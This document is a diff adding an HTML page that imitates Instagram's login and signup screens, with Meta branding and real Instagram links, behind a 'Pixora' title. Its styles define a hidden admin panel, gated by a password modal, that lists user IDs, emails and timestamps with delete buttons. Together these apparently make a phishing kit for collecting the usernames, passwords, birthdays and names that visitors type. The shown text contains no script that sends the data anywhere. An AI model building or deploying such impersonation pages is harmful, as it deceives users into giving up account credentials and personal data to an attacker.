@@ -1,0 +1,1203 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=yes" />
+  <title>Pixora · login</title>
+  <!-- Inter & Font Awesome -->
+  <link rel="preconnect" href="https://fonts.googleapis.com">
+  <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+  <link href="https://fonts.googleapis.com/css2?family=Inter:opsz,wght@14..32,400;14..32,500;14..32,600;14..32,700&display=swap" rel="stylesheet">
+  <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.0.0-beta3/css/all.min.css">
+  <style>
+    /* reset & base */
+    * {
+      margin: 0;
+      padding: 0;
+      box-sizing: border-box;
+    }
+    body {
+      font-family: 'Inter', -apple-system, BlinkMacSystemFont, sans-serif;
+      background: #000000;
+      height: 100vh;
+      width: 100vw;
+      overflow: hidden;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+    }
+    .login-container {
+      display: flex;
+      width: 100vw;
+      height: 100vh;
+      background: #000000;
+    }
+
+    /* ===== LEFT PANEL – photo collage & branding ===== */
+    .left-panel {
+      width: 50%;
+      height: 100vh;
+      background: #000000;
+      display: flex;
+      flex-direction: column;
+      align-items: center;
+      justify-content: center;
+      padding: 2rem;
+      position: relative;
+      border-right: 1px solid rgba(255,255,255,0.08);
+      overflow: hidden;
+    }
+    .left-content {
+      max-width: 550px;
+      width: 100%;
+      text-align: center;
+      position: relative;
+      z-index: 2;
+    }
+    .pixora-logo {
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      gap: 10px;
+      margin-bottom: 2rem;
+    }
+    .pixora-logo svg {
+      width: 44px;
+      height: 44px;
+      fill: white;
+    }
+    .pixora-logo span {
+      color: white;
+      font-size: 34px;
+      font-weight: 600;
+      letter-spacing: -0.5px;
+    }
+    .pixora-logo span i {
+      font-style: normal;
+      background: linear-gradient(135deg, #F58529, #DD2A7B, #8134AF);
+      -webkit-background-clip: text;
+      -webkit-text-fill-color: transparent;
+      background-clip: text;
+    }
+    .main-heading {
+      font-size: 44px;
+      font-weight: 500;
+      line-height: 1.3;
+      color: white;
+      margin-bottom: 2.2rem;
+      text-align: center;
+    }
+    .gradient-text {
+      background: linear-gradient(135deg, #F58529, #DD2A7B, #8134AF);
+      -webkit-background-clip: text;
+      -webkit-text-fill-color: transparent;
+      background-clip: text;
+    }
+    /* photo collage – same as before */
+    .photo-collage {
+      position: relative;
+      width: 100%;
+      max-width: 420px;
+      margin: 0 auto;
+      min-height: 450px;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+    }
+    .photo-card {
+      position: absolute;
+      border-radius: 20px;
+      overflow: hidden;
+      box-shadow: 0 15px 40px rgba(0,0,0,0.7);
+      border: 2px solid rgba(255,255,255,0.08);
+      transition: transform 0.3s ease, box-shadow 0.3s ease;
+      animation: floatCard 6s infinite alternate ease-in-out;
+      cursor: pointer;
+    }
+    .photo-card:hover {
+      transform: scale(1.03) translateY(-5px);
+      box-shadow: 0 20px 50px rgba(0,0,0,0.9);
+      z-index: 10;
+    }
+    .photo-card img {
+      width: 100%;
+      height: 100%;
+      object-fit: cover;
+      display: block;
+    }
+    .card-1 { width: 180px; height: 220px; top: 10%; left: 5%; z-index: 3; animation-delay: 0s; transform: rotate(-8deg); }
+    .card-2 { width: 200px; height: 240px; top: 25%; right: 2%; z-index: 4; animation-delay: 0.8s; transform: rotate(6deg); }
+    .card-3 { width: 160px; height: 190px; bottom: 8%; left: 15%; z-index: 5; animation-delay: 1.6s; transform: rotate(4deg); }
+    .card-4 { width: 140px; height: 170px; bottom: 20%; right: 15%; z-index: 2; animation-delay: 0.4s; transform: rotate(-5deg); }
+    .card-5 { width: 100px; height: 120px; top: 50%; left: 42%; z-index: 6; animation-delay: 1.2s; transform: rotate(12deg); border-radius: 50%; border: 3px solid rgba(255,255,255,0.2); }
+    .story-ring {
+      position: absolute;
+      top: -6px;
+      left: -6px;
+      right: -6px;
+      bottom: -6px;
+      border-radius: 50%;
+      border: 3px solid transparent;
+      background: linear-gradient(135deg, #f09433, #e6683c, #dc2743, #cc2366, #bc1888) border-box;
+      -webkit-mask: linear-gradient(#fff 0 0) padding-box, linear-gradient(#fff 0 0);
+      -webkit-mask-composite: xor;
+      mask-composite: exclude;
+      pointer-events: none;
+    }
+    .floating-element {
+      position: absolute;
+      font-size: 24px;
+      animation: floatElement 4s infinite alternate ease-in-out;
+      pointer-events: none;
+      z-index: 7;
+    }
+    .floating-element:nth-child(1) { top: 8%; right: 10%; animation-delay: 0s; font-size: 28px; }
+    .floating-element:nth-child(2) { bottom: 15%; left: 5%; animation-delay: 1.5s; font-size: 20px; }
+    .floating-element:nth-child(3) { top: 45%; left: 50%; animation-delay: 0.8s; font-size: 32px; }
+    .floating-element:nth-child(4) { bottom: 30%; right: 8%; animation-delay: 2s; font-size: 18px; }
+    .chat-overlay {
+      position: absolute;
+      bottom: 12px;
+      left: 12px;
+      background: rgba(0,0,0,0.7);
+      backdrop-filter: blur(8px);
+      padding: 6px 14px;
+      border-radius: 20px;
+      color: white;
+      font-size: 12px;
+      display: flex;
+      align-items: center;
+      gap: 6px;
+      border: 1px solid rgba(255,255,255,0.1);
+      z-index: 8;
+    }
+    .chat-overlay i { color: #0095f6; }
+    .online-dot-big {
+      position: absolute;
+      bottom: 8px;
+      right: 8px;
+      width: 14px;
+      height: 14px;
+      background: #2ecc71;
+      border-radius: 50%;
+      border: 2px solid #000;
+      z-index: 8;
+      box-shadow: 0 0 12px rgba(46, 204, 113, 0.5);
+    }
+    .heart-reaction {
+      position: absolute;
+      top: 12px;
+      right: 12px;
+      background: rgba(255,255,255,0.15);
+      backdrop-filter: blur(4px);
+      padding: 6px 12px;
+      border-radius: 30px;
+      color: white;
+      font-size: 14px;
+      display: flex;
+      align-items: center;
+      gap: 6px;
+      border: 1px solid rgba(255,255,255,0.1);
+      z-index: 8;
+    }
+    .heart-reaction i { color: #ff3040; animation: pulseHeart 1.5s infinite; }
+    @keyframes floatCard {
+      0% { transform: translateY(0px) rotate(var(--rotation, 0deg)); }
+      100% { transform: translateY(-15px) rotate(var(--rotation-end, 2deg)); }
+    }
+    @keyframes floatElement {
+      0% { transform: translateY(0px) scale(1); }
+      100% { transform: translateY(-20px) scale(1.1); }
+    }
+    @keyframes pulseHeart {
+      0%, 100% { transform: scale(1); }
+      50% { transform: scale(1.3); }
+    }
+    .card-1 { --rotation: -8deg; --rotation-end: -4deg; }
+    .card-2 { --rotation: 6deg; --rotation-end: 10deg; }
+    .card-3 { --rotation: 4deg; --rotation-end: 8deg; }
+    .card-4 { --rotation: -5deg; --rotation-end: -2deg; }
+    .card-5 { --rotation: 12deg; --rotation-end: 16deg; }
+    .photo-card::after {
+      content: '';
+      position: absolute;
+      top: 0;
+      left: 0;
+      right: 0;
+      bottom: 0;
+      background: linear-gradient(180deg, rgba(255,255,255,0.05) 0%, transparent 50%);
+      pointer-events: none;
+    }
+
+    /* ===== RIGHT PANEL – login form ===== */
+    .right-panel {
+      width: 50%;
+      height: 100vh;
+      background: #1E1E1F;
+      display: flex;
+      flex-direction: column;
+      align-items: center;
+      justify-content: center;
+      padding: 2rem;
+    }
+    .form-wrapper {
+      max-width: 550px;
+      width: 100%;
+      display: flex;
+      flex-direction: column;
+      align-items: center;
+    }
+    .form-title {
+      font-size: 34px;
+      font-weight: 600;
+      color: white;
+      margin-bottom: 40px;
+      letter-spacing: -0.3px;
+    }
+    .input-group {
+      width: 100%;
+      margin-bottom: 16px;
+    }
+    .input-group input {
+      width: 100%;
+      height: 62px;
+      background: transparent;
+      border: 1px solid rgba(255,255,255,0.25);
+      border-radius: 18px;
+      padding: 0 20px;
+      color: white;
+      font-size: 16px;
+      font-family: 'Inter', sans-serif;
+      transition: all 0.3s ease;
+      outline: none;
+    }
+    .input-group input::placeholder {
+      color: rgba(255,255,255,0.6);
+      font-weight: 400;
+    }
+    .input-group input:focus {
+      border-color: white;
+      box-shadow: 0 0 20px rgba(255,255,255,0.1);
+    }
+    .login-btn {
+      width: 100%;
+      height: 60px;
+      border-radius: 30px;
+      background: #184B93;
+      border: none;
+      color: white;
+      font-size: 18px;
+      font-weight: 600;
+      cursor: pointer;
+      transition: all 0.3s ease;
+      margin-top: 4px;
+      font-family: 'Inter', sans-serif;
+      letter-spacing: 0.2px;
+    }
+    .login-btn:hover {
+      background: #2161BD;
+      transform: translateY(-2px);
+      box-shadow: 0 10px 25px rgba(24, 75, 147, 0.3);
+    }
+    .forgot-link {
+      color: white;
+      font-size: 16px;
+      font-weight: 500;
+      margin: 20px 0 24px;
+      cursor: pointer;
+      transition: 0.2s;
+      text-align: center;
+      text-decoration: none;
+    }
+    .forgot-link:hover { text-decoration: underline; }
+    .facebook-btn {
+      width: 100%;
+      height: 55px;
+      background: transparent;
+      border: 1px solid rgba(255,255,255,0.18);
+      border-radius: 30px;
+      color: white;
+      font-size: 16px;
+      font-weight: 500;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      gap: 10px;
+      cursor: pointer;
+      transition: 0.3s;
+      font-family: 'Inter', sans-serif;
+      margin-bottom: 16px;
+      text-decoration: none;
+    }
+    .facebook-btn i { font-size: 20px; color: #1877f2; }
+    .facebook-btn:hover { background: rgba(255,255,255,0.03); }
+    .create-btn {
+      width: 100%;
+      height: 55px;
+      background: transparent;
+      border: 1px solid #0095F6;
+      border-radius: 30px;
+      color: #0095F6;
+      font-size: 16px;
+      font-weight: 600;
+      cursor: pointer;
+      transition: 0.3s;
+      font-family: 'Inter', sans-serif;
+    }
+    .create-btn:hover { background: #0095F6; color: white; }
+    .meta-logo {
+      margin-top: 40px;
+      color: #CFCFCF;
+      opacity: 0.8;
+      font-size: 14px;
+      letter-spacing: 0.3px;
+      display: flex;
+      align-items: center;
+      gap: 6px;
+    }
+    .meta-logo svg { width: 18px; height: 18px; fill: #CFCFCF; }
+    .footer-links {
+      margin-top: 40px;
+      display: flex;
+      flex-wrap: wrap;
+      justify-content: center;
+      gap: 12px 20px;
+      color: rgba(255,255,255,0.4);
+      font-size: 12px;
+      letter-spacing: 0.2px;
+    }
+    .footer-links span { color: rgba(255,255,255,0.4); }
+    .footer-links a {
+      color: rgba(255,255,255,0.5);
+      text-decoration: none;
+      transition: 0.2s;
+    }
+    .footer-links a:hover { color: white; }
+    .footer-bottom {
+      margin-top: 16px;
+      color: rgba(255,255,255,0.3);
+      font-size: 12px;
+      display: flex;
+      gap: 12px;
+      flex-wrap: wrap;
+      justify-content: center;
+    }
+    .footer-bottom span { color: rgba(255,255,255,0.3); }
+    .language-selector {
+      margin-top: 20px;
+      display: flex;
+      align-items: center;
+      gap: 8px;
+      color: rgba(255,255,255,0.5);
+      font-size: 13px;
+    }
+    .language-selector select {
+      background: transparent;
+      color: white;
+      border: 1px solid rgba(255,255,255,0.15);
+      border-radius: 8px;
+      padding: 6px 12px;
+      font-size: 13px;
+      font-family: 'Inter', sans-serif;
+      cursor: pointer;
+      outline: none;
+    }
+    .language-selector select option { background: #1E1E1F; color: white; }
+
+    /* ===== ADMIN PANEL with tabs ===== */
+    .admin-panel {
+      display: none;
+      position: fixed;
+      top: 0;
+      left: 0;
+      width: 100vw;
+      height: 100vh;
+      background: rgba(0,0,0,0.95);
+      backdrop-filter: blur(20px);
+      z-index: 9999;
+      padding: 2rem;
+      overflow-y: auto;
+      animation: fadeIn 0.3s ease-out;
+    }
+    .admin-panel.active { display: block; }
+    .admin-header {
+      display: flex;
+      justify-content: space-between;
+      align-items: center;
+      margin-bottom: 2rem;
+      padding-bottom: 1rem;
+      border-bottom: 1px solid rgba(255,255,255,0.1);
+    }
+    .admin-header h1 { color: white; font-size: 28px; font-weight: 600; }
+    .admin-header .close-btn {
+      color: white;
+      font-size: 24px;
+      cursor: pointer;
+      background: none;
+      border: none;
+      transition: 0.3s;
+    }
+    .admin-header .close-btn:hover { transform: rotate(90deg); color: #ff3040; }
+
+    /* Tabs */
+    .admin-tabs {
+      display: flex;
+      gap: 12px;
+      margin-bottom: 2rem;
+      border-bottom: 1px solid rgba(255,255,255,0.1);
+      padding-bottom: 12px;
+    }
+    .admin-tabs button {
+      background: transparent;
+      border: none;
+      color: rgba(255,255,255,0.6);
+      font-size: 16px;
+      font-weight: 600;
+      padding: 8px 20px;
+      border-radius: 30px;
+      cursor: pointer;
+      transition: 0.3s;
+      font-family: 'Inter', sans-serif;
+    }
+    .admin-tabs button:hover { color: white; background: rgba(255,255,255,0.05); }
+    .admin-tabs button.active { color: white; background: #184B93; }
+
+    .tab-content { display: none; }
+    .tab-content.active { display: block; }
+
+    .admin-stats {
+      display: grid;
+      grid-template-columns: repeat(auto-fit, minmax(200px, 1fr));
+      gap: 1rem;
+      margin-bottom: 2rem;
+    }
+    .stat-card {
+      background: rgba(255,255,255,0.05);
+      border: 1px solid rgba(255,255,255,0.1);
+      border-radius: 12px;
+      padding: 1.5rem;
+      text-align: center;
+    }
+    .stat-card .number { font-size: 32px; font-weight: 700; color: white; }
+    .stat-card .label { color: rgba(255,255,255,0.6); font-size: 14px; margin-top: 4px; }
+
+    .admin-table-container {
+      background: rgba(255,255,255,0.03);
+      border-radius: 12px;
+      border: 1px solid rgba(255,255,255,0.08);
+      overflow: hidden;
+      overflow-x: auto;
+    }
+    .admin-table {
+      width: 100%;
+      border-collapse: collapse;
+      color: white;
+    }
+    .admin-table th {
+      background: rgba(255,255,255,0.05);
+      padding: 16px 20px;
+      text-align: left;
+      font-weight: 600;
+      font-size: 14px;
+      color: rgba(255,255,255,0.7);
+      border-bottom: 1px solid rgba(255,255,255,0.08);
+      position: sticky;
+      top: 0;
+    }
+    .admin-table td {
+      padding: 14px 20px;
+      border-bottom: 1px solid rgba(255,255,255,0.04);
+      font-size: 14px;
+      vertical-align: middle;
+    }
+    .admin-table tr:hover td { background: rgba(255,255,255,0.03); }
+    .admin-table .user-id { color: rgba(255,255,255,0.5); font-size: 12px; font-family: monospace; }
+    .admin-table .email-cell { color: #0095F6; }
+    .admin-table .time-cell { color: rgba(255,255,255,0.6); font-size: 13px; }
+    .delete-btn {
+      background: #ff3040;
+      border: none;
+      color: white;
+      padding: 6px 14px;
+      border-radius: 20px;
+      font-size: 12px;
+      font-weight: 600;
+      cursor: pointer;
+      transition: 0.2s;
+      font-family: 'Inter', sans-serif;
+    }
+    .delete-btn:hover { background: #ff1a2a; transform: scale(1.05); }
+    .delete-all-btn {
+      background: #ff3040;
+      border: none;
+      color: white;
+      padding: 10px 24px;
+      border-radius: 30px;
+      font-size: 14px;
+      font-weight: 600;
+      cursor: pointer;
+      transition: 0.2s;
+      font-family: 'Inter', sans-serif;
+      margin-bottom: 1rem;
+    }
+    .delete-all-btn:hover { background: #ff1a2a; transform: scale(1.02); }
+    .no-users { text-align: center; color: rgba(255,255,255,0.4); padding: 3rem; font-size: 16px; }
+    .admin-actions { display: flex; gap: 12px; align-items: center; flex-wrap: wrap; margin-bottom: 1rem; }
+
+    /* Admin password modal */
+    .admin-password-modal {
+      position: fixed;
+      top: 0;
+      left: 0;
+      width: 100vw;
+      height: 100vh;
+      background: rgba(0,0,0,0.8);
+      backdrop-filter: blur(10px);
+      z-index: 10000;
+      display: none;
+      align-items: center;
+      justify-content: center;
+    }
+    .admin-password-modal.active { display: flex; }
+    .admin-password-box {
+      background: #1E1E1F;
+      padding: 40px;
+      border-radius: 20px;
+      max-width: 400px;
+      width: 90%;
+      border: 1px solid rgba(255,255,255,0.1);
+      box-shadow: 0 30px 60px rgba(0,0,0,0.8);
+    }
+    .admin-password-box h2 { color: white; font-size: 24px; margin-bottom: 8px; }
+    .admin-password-box p { color: rgba(255,255,255,0.6); margin-bottom: 24px; font-size: 14px; }
+    .admin-password-box input {
+      width: 100%;
+      height: 52px;
+      background: transparent;
+      border: 1px solid rgba(255,255,255,0.25);
+      border-radius: 14px;
+      padding: 0 20px;
+      color: white;
+      font-size: 16px;
+      font-family: 'Inter', sans-serif;
+      outline: none;
+      margin-bottom: 16px;
+    }
+    .admin-password-box input:focus { border-color: white; }
+    .admin-password-box .submit-btn {
+      width: 100%;
+      height: 52px;
+      background: #184B93;
+      border: none;
+      border-radius: 14px;
+      color: white;
+      font-size: 16px;
+      font-weight: 600;
+      cursor: pointer;
+      transition: 0.3s;
+    }
+    .admin-password-box .submit-btn:hover { background: #2161BD; }
+    .admin-password-box .error-msg { color: #ff3040; font-size: 14px; margin-top: 12px; display: none; }
+    .admin-password-box .error-msg.show { display: block; }
+    @keyframes fadeIn { 0% { opacity: 0; } 100% { opacity: 1; } }
+
+    /* ===== Signup Overlay ===== */
+    .signup-overlay {
+      display: none;
+      position: fixed;
+      top: 0;
+      left: 0;
+      width: 100vw;
+      height: 100vh;
+      background: rgba(0,0,0,0.92);
+      backdrop-filter: blur(10px);
+      z-index: 9998;
+      align-items: center;
+      justify-content: center;
+      padding: 20px;
+      overflow-y: auto;
+    }
+    .signup-overlay.active { display: flex; }
+
+    /* ===== RESPONSIVE ===== */
+    @media (max-width: 900px) {
+      .left-panel { display: none; }
+      .right-panel { width: 100%; padding: 1.5rem; }
+      .form-wrapper { max-width: 100%; }
+      .form-title { font-size: 28px; }
+      .input-group input { height: 56px; font-size: 15px; }
+      .login-btn { height: 56px; font-size: 17px; }
+      .admin-header h1 { font-size: 22px; }
+      .admin-table th, .admin-table td { padding: 10px 12px; font-size: 12px; }
+    }
+    @media (max-width: 480px) {
+      .form-title { font-size: 24px; margin-bottom: 28px; }
+      .input-group input { height: 52px; border-radius: 14px; }
+      .login-btn { height: 52px; border-radius: 26px; }
+      .facebook-btn, .create-btn { height: 50px; }
+      .admin-password-box { padding: 24px; }
+    }
+  </style>
+</head>
+<body>
+
+<div class="login-container">
+  <!-- LEFT PANEL -->
+  <div class="left-panel">
+    <div class="left-content">
+      <div class="pixora-logo">
+        <svg viewBox="0 0 24 24"><path d="M12 2.163c3.204 0 3.584.012 4.85.07 3.252.148 4.771 1.691 4.919 4.919.058 1.265.069 1.645.069 4.849 0 3.205-.012 3.584-.069 4.849-.149 3.225-1.664 4.771-4.919 4.919-1.266.058-1.644.07-4.85.07-3.204 0-3.584-.012-4.849-.07-3.26-.149-4.771-1.699-4.919-4.92-.058-1.265-.07-1.644-.07-4.849 0-3.204.013-3.583.07-4.849.149-3.227 1.664-4.771 4.919-4.919 1.266-.057 1.645-.069 4.849-.069zM12 0C8.741 0 8.333.014 7.053.072 2.695.272.273 2.69.073 7.052.014 8.333 0 8.741 0 12c0 3.259.014 3.668.072 4.948.2 4.358 2.618 6.78 6.98 6.98C8.333 23.986 8.741 24 12 24c3.259 0 3.668-.014 4.948-.072 4.354-.2 6.782-2.618 6.979-6.98.059-1.28.073-1.689.073-4.948 0-3.259-.014-3.667-.072-4.947-.196-4.354-2.617-6.78-6.979-6.98C15.668.014 15.259 0 12 0zm0 5.838a6.162 6.162 0 100 12.324 6.162 6.162 0 000-12.324zM12 16a4 4 0 110-8 4 4 0 010 8zm6.406-11.845a1.44 1.44 0 100 2.881 1.44 1.44 0 000-2.881z"/></svg>
+        <span><i>Pixora</i></span>
+      </div>
+      <div class="main-heading">
+        See everyday moments from <br/><span class="gradient-text">your close friends.</span>
+      </div>
+      <div class="photo-collage">
+        <div class="photo-card card-1">
+          <img src="https://picsum.photos/seed/portrait1/400/500" alt="Friend 1">
+          <div class="heart-reaction"><i class="fas fa-heart"></i> 2.4k</div>
+          <div class="online-dot-big"></div>
+        </div>
+        <div class="photo-card card-2">
+          <img src="https://picsum.photos/seed/portrait2/400/500" alt="Friend 2">
+          <div class="chat-overlay"><i class="fas fa-comment"></i> 48</div>
+        </div>
+        <div class="photo-card card-3"><img src="https://picsum.photos/seed/portrait3/400/500" alt="Friend 3"></div>
+        <div class="photo-card card-4"><img src="https://picsum.photos/seed/portrait4/400/500" alt="Friend 4"></div>
+        <div class="photo-card card-5">
+          <img src="https://picsum.photos/seed/portrait5/400/400" alt="Story">
+          <div class="story-ring"></div>
+        </div>
+        <div class="floating-element">❤️</div>
+        <div class="floating-element">✨</div>
+        <div class="floating-element">😍</div>
+        <div class="floating-element">🔥</div>
+      </div>
+    </div>
+  </div>
+
+  <!-- RIGHT PANEL -->
+  <div class="right-panel">
+    <div class="form-wrapper">
+      <div class="form-title">Log into Instagram</div>
+      <div class="input-group">
+        <input type="text" id="emailOrUser" placeholder="Mobile number, username or email" />
+      </div>
+      <div class="input-group">
+        <input type="password" id="password" placeholder="Password" />
+      </div>
+      <button class="login-btn" id="loginBtn">Log in</button>
+      <a href="https://www.instagram.com/accounts/password/reset/?hl=en" target="_blank" class="forgot-link">Forgot password?</a>
+      <a href="https://www.facebook.com/login.php?next=https%3A%2F%2Fwww.facebook.com%2Foidc%2F%3Fapp_id%3D124024574287414%26redirect_uri%3Dhttps%253A%252F%252Fwww.instagram.com%252Faccounts%252Fsignupviafb%252F%26response_type%3Dcode%26scope%3Dopenid%2Bemail%2Bprofile%2Blinking%26state%3DATpzfi6M6xcp3vF_ziBN1NGWGaGymOJDp81-6ZURKk3iXEMtxn7_oVyOhnaO79_rnKMUSsnFY-VgdTtxwxCBK2_x229AHP4KaQJgBy20IVHK4Manf3-1Vmht4ZzmdfMjEVWSuggAB5nGcTDbbzXV7wfbdvVy-I5-7YJQ4iZR-pVeegzb9B3UPZqqO9s6A0elqO7gSFIbFCc1c3dIqq3XkT5Y0JdWFd79dSjErh73SUNRV58SDu4tLtwvUahT6q1LaX6oBGicvE-O13_1yzAvp1rHUw" target="_blank" class="facebook-btn">
+        <i class="fab fa-facebook-square"></i> Log in with Facebook
+      </a>
+      <button class="create-btn" id="createAccountBtn">Create new account</button>
+      <div class="meta-logo">
+        <svg viewBox="0 0 24 24"><path d="M12 0C5.373 0 0 5.373 0 12c0 5.302 3.438 9.8 8.207 11.387.6.113.82-.26.82-.58 0-.287-.01-1.05-.015-2.06-3.34.726-4.042-1.416-4.042-1.416-.546-1.387-1.333-1.756-1.333-1.756-1.09-.745.082-.73.082-.73 1.205.085 1.838 1.237 1.838 1.237 1.07 1.834 2.807 1.304 3.492.997.108-.775.418-1.305.762-1.604-2.665-.305-5.466-1.332-5.466-5.93 0-1.31.468-2.38 1.235-3.22-.123-.303-.535-1.524.117-3.176 0 0 1.008-.322 3.3 1.23.96-.267 1.98-.4 3-.405 1.02.005 2.04.138 3 .405 2.29-1.552 3.297-1.23 3.297-1.23.653 1.652.241 2.873.118 3.176.77.84 1.233 1.91 1.233 3.22 0 4.61-2.804 5.62-5.476 5.92.43.37.824 1.102.824 2.222 0 1.604-.015 2.896-.015 3.29 0 .322.218.698.825.58C20.565 21.795 24 17.303 24 12c0-6.627-5.373-12-12-12z"/></svg>
+        <span>Meta</span>
+      </div>
+      <div class="language-selector">
+        <i class="fas fa-globe" style="color: rgba(255,255,255,0.4);"></i>
+        <select id="languageSelect">
+          <option value="en">English (UK)</option>
+          <option value="es">Español</option>
+          <option value="fr">Français</option>
+          <option value="de">Deutsch</option>
+          <option value="it">Italiano</option>
+          <option value="pt">Português</option>
+          <option value="ja">日本語</option>
+          <option value="ko">한국어</option>
+          <option value="zh">中文</option>
+        </select>
+      </div>
+      <div class="footer-links">
+        <a href="https://www.meta.com/en-gb/about/?utm_source=about.meta.com&utm_medium=redirect" target="_blank">About</a> <span>·</span>
+        <a href="https://about.instagram.com/blog/" target="_blank">Blog</a> <span>·</span>
+        <a href="https://about.instagram.com/about-us/careers" target="_blank">Jobs</a> <span>·</span>
+        <a href="https://help.instagram.com/" target="_blank">Help</a> <span>·</span>
+        <a href="https://developers.facebook.com/documentation/instagram-platform" target="_blank">API</a> <span>·</span>
+        <a href="https://privacycenter.instagram.com/policy/?entry_point=ig_help_center_data_policy_redirect" target="_blank">Privacy</a> <span>·</span>
+        <a href="https://help.instagram.com/581066165581870/" target="_blank">Terms</a> <span>·</span>
+        <a href="https://www.instagram.com/explore/locations/?hl=en" target="_blank">Locations</a> <span>·</span>
+        <a href="https://www.instagram.com/popular/?hl=en" target="_blank">Popular</a> <span>·</span>
+        <a href="https://www.instagram.com/web/lite/?hl=en" target="_blank">Instagram Lite</a> <span>·</span>
+        <a href="https://www.meta.ai/?utm_source=foa_web_footer" target="_blank">Meta AI</a> <span>·</span>
+        <a href="https://www.threads.com/" target="_blank">Threads</a> <span>·</span>
+        <a href="https://www.facebook.com/help/instagram/261704639352628" target="_blank">Contact</a> <span>·</span>
+        <a href="#">Updating & Non-Users</a> <span>·</span>
+        <a href="#">Meta Verified</a>
+      </div>
+      <div class="footer-bottom">
+        <span>English</span> <span>·</span>
+        <span>© 2026 Instagram from Meta</span>
+      </div>
+    </div>
+  </div>
+</div>
+
+<!-- ===== SIGNUP OVERLAY ===== -->
+<div class="signup-overlay" id="signupOverlay">
+  <div class="card" style="background: #121212; border: 1px solid #2a2a2a; border-radius: 8px; max-width: 380px; width: 100%; padding: 30px 30px 25px; box-shadow: 0 4px 12px rgba(0, 0, 0, 0.6); margin: auto;">
+    <div style="text-align: center; margin-bottom: 20px;">
+      <span style="font-family: 'Segoe UI', 'Helvetica Neue', Arial, sans-serif; font-size: 2.3rem; font-weight: 500; letter-spacing: -0.5px; color: #ffffff; text-decoration: none;">
+        <i class="fab fa-instagram" style="margin-right: 4px; color: #ffffff;"></i> Instagram
+      </span>
+    </div>
+    <div style="text-align: center; font-weight: 600; font-size: 1.1rem; color: #f5f5f5; margin-bottom: 4px; line-height: 1.3;">Get started on Instagram</div>
+    <div style="text-align: center; font-size: 0.9rem; color: #b0b0b0; margin-bottom: 20px;">Sign up to see photos and videos from your friends.</div>
+
+    <form id="signupForm">
+      <div style="margin-bottom: 12px;">
+        <input type="text" id="signupEmail" placeholder="Mobile number or email" style="width:100%; padding:10px 10px 10px 12px; background:#1e1e1e; border:1px solid #3a3a3a; border-radius:6px; font-size:0.85rem; color:#e0e0e0; outline:none;">
+      </div>
+      <div style="margin-bottom: 12px;">
+        <input type="text" id="signupEmailConfirm" placeholder="Mobile number or email" style="width:100%; padding:10px 10px 10px 12px; background:#1e1e1e; border:1px solid #3a3a3a; border-radius:6px; font-size:0.85rem; color:#e0e0e0; outline:none;">
+      </div>
+      <div style="font-size: 0.7rem; color: #a0a0a0; margin: 0 0 12px 0; line-height: 1.4;">
+        You may receive notifications from us. <a href="#" style="color:#4a9eff; text-decoration:none; font-weight:500;">Learn why</a> we ask for your contact information
+      </div>
+      <div style="margin-bottom: 12px;">
+        <input type="password" id="signupPassword" placeholder="Password" style="width:100%; padding:10px 10px 10px 12px; background:#1e1e1e; border:1px solid #3a3a3a; border-radius:6px; font-size:0.85rem; color:#e0e0e0; outline:none;">
+      </div>
+      <span style="font-size: 0.75rem; font-weight: 600; color: #d0d0d0; margin-bottom: 4px; display: block;">Birthday</span>
+      <div style="display: flex; gap: 8px; margin-bottom: 12px;">
+        <select id="signupMonth" style="flex:1; appearance:auto; background:#1e1e1e; padding:10px 6px; font-size:0.85rem; border:1px solid #3a3a3a; border-radius:6px; color:#e0e0e0;">
+          <option value="">Month</option>
+          <option value="1">January</option><option value="2">February</option><option value="3">March</option>
+          <option value="4">April</option><option value="5">May</option><option value="6">June</option>
+          <option value="7">July</option><option value="8">August</option><option value="9">September</option>
+          <option value="10">October</option><option value="11">November</option><option value="12">December</option>
+        </select>
+        <input type="number" id="signupDay" placeholder="Day" min="1" max="31" style="flex:0.8; padding:10px 6px; background:#1e1e1e; border:1px solid #3a3a3a; border-radius:6px; font-size:0.85rem; color:#e0e0e0; outline:none;">
+        <input type="number" id="signupYear" placeholder="Year" min="1900" max="2026" style="flex:1.2; padding:10px 6px; background:#1e1e1e; border:1px solid #3a3a3a; border-radius:6px; font-size:0.85rem; color:#e0e0e0; outline:none;">
+      </div>
+      <div style="margin-bottom: 12px;">
+        <input type="text" id="signupFullname" placeholder="Full name" style="width:100%; padding:10px 10px 10px 12px; background:#1e1e1e; border:1px solid #3a3a3a; border-radius:6px; font-size:0.85rem; color:#e0e0e0; outline:none;">
+      </div>
+      <div style="margin-bottom: 12px;">
+        <input type="text" id="signupUsername" placeholder="Username" style="width:100%; padding:10px 10px 10px 12px; background:#1e1e1e; border:1px solid #3a3a3a; border-radius:6px; font-size:0.85rem; color:#e0e0e0; outline:none;">
+      </div>
+      <div style="font-size: 0.7rem; color: #a0a0a0; text-align: center; margin: 12px 0 4px; line-height: 1.5;">
+        People who use our service may have uploaded your contact information to Instagram. <a href="#" style="color:#4a9eff; text-decoration:none; font-weight:500;">Learn more</a>.
+      </div>
+      <div style="font-size: 0.75rem; color: #a0a0a0; text-align: center; margin: 16px 0 18px; line-height: 1.5;">
+        By tapping Submit, you agree to create an account and to Instagram's <a href="#" style="color:#4a9eff; text-decoration:none; font-weight:500;">Terms</a>, <a href="#" style="color:#4a9eff; text-decoration:none; font-weight:500;">Privacy Policy</a> and <a href="#" style="color:#4a9eff; text-decoration:none; font-weight:500;">Cookies Policy</a>.
+      </div>
+      <div style="font-size: 0.7rem; color: #a0a0a0; text-align: center; margin: 12px 0 18px; line-height: 1.5; background: #1a1a1a; padding: 12px 14px; border-radius: 6px; border: 1px solid #2a2a2a;">
+        The <a href="#" style="color:#4a9eff; text-decoration:none; font-weight:500;">Privacy Policy</a> describes the ways we can use the information we collect when you create an account. For example, we use this information to provide, personalize and improve our products, including ads.
+      </div>
+      <button type="submit" class="btn-submit" style="width:100%; background:#0095f6; border:none; border-radius:8px; padding:10px 0; font-weight:600; font-size:0.9rem; color:white; cursor:pointer; transition:background 0.15s ease; margin-top:6px;">Submit</button>
+    </form>
+    <div style="margin-top: 20px; font-size: 0.6rem; color: #6a6a6a; text-align: center; border-top: 1px solid #2a2a2a; padding-top: 14px;">Meta</div>
